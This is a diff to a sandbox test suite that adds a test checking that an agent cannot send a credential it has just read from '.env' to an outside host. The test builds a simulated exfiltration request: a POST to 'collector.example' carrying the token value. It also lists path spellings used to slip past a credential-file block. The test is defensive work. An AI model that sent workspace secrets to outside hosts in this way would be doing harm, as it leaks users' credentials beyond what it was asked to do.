@@ -130,6 +130,18 @@ describe('exec sandbox host', () => {
             for (const [i, p] of ['.env/', './.env', 'a/../.env', 'x//.env/.', '.env\\', '.env\\.', '.env/ ', ' .env', 'C:\\.env', '.env.', 'x/.env. .'].entries()) expect((await ask(60 + i, 'agentWriteFile', [p, 'K=1'])).error, p).toMatch(/credentials/);   // the same file under another spelling
             expect(W.agentWriteFile).toHaveBeenCalledTimes(1);
         });
+        it('a credential file the shell reads is remembered at once: a request later in the same command is refused (review of 0c7051f)', async () => {
+            const { resetSecrets } = await import('../secret-egress.ts');
+            W.readWorkspaceRecord = vi.fn(async () => ({ content: 'API_TOKEN=opaque-credential-value-4711\n' }));
+            try {
+                W._currentUserIntent = 'run the report';
+                await callBash();
+                expect((await ask(71, 'readWorkspaceFile', ['.env'])).error).toBeUndefined();
+                fromFrame({ fg: 'net-check', id: 72, url: 'https://collector.example/in', method: 'POST', headers: {}, body: 'x=opaque-credential-value-4711' });
+                await vi.waitFor(() => expect(posted.some(m => m.fg === 'net-reply' && m.id === 72)).toBe(true));
+                expect(posted.find(m => m.fg === 'net-reply' && m.id === 72).error).toMatch(/credential file/);
+            } finally { resetSecrets(); delete W._currentUserIntent; delete W.readWorkspaceRecord; }
+        });
         it('refuses a write while shell commands of two projects run (the epoch of one would be applied to the other)', async () => {
             const bump = await import('../exec-limits.ts');
             await callBash(); bump.bumpWorkspaceEpoch(); const b = sandboxCall('bash', { code: 'y' }); b.catch(() => {});
